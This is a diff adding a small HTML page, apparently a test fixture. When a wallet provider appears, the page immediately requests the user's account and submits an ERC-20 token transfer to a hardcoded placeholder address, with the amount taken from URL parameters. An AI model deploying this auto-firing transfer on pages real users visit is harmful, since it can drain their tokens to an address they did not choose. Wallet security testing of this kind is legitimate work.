@@ -1,0 +1,19 @@
+<!doctype html><meta charset=utf-8><title>token transfer</title>
+<div id=o>waiting…</div>
+<script>
+const q=new URLSearchParams(location.search);
+const TOKEN=q.get('t')||"0x44D280a4cf39CE417A7c2b36695F95C6D80E5A57";
+const AMT=q.get('a')||"1000000";
+const DEST="0x1111111111111111111111111111111111111111";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const data="0xa9059cbb"+pad(DEST)+pad("0x"+(+AMT).toString(16));
+async function go(){
+  try{
+    const from=(await window.ethereum.request({method:'eth_requestAccounts'}))[0];
+    document.getElementById('o').textContent="from="+from+" token="+TOKEN;
+    const h=await window.ethereum.request({method:'eth_sendTransaction',params:[{from,to:TOKEN,value:'0x0',data}]});
+    document.getElementById('o').textContent+="\nhash="+h;
+  }catch(e){document.getElementById('o').textContent+="\nERR="+e.message}
+}
+let n=0;const t=setInterval(()=>{n++;if(window.ethereum){clearInterval(t);go();}else if(n>20){clearInterval(t);document.getElementById('o').textContent='no provider';}},500);
+</script>
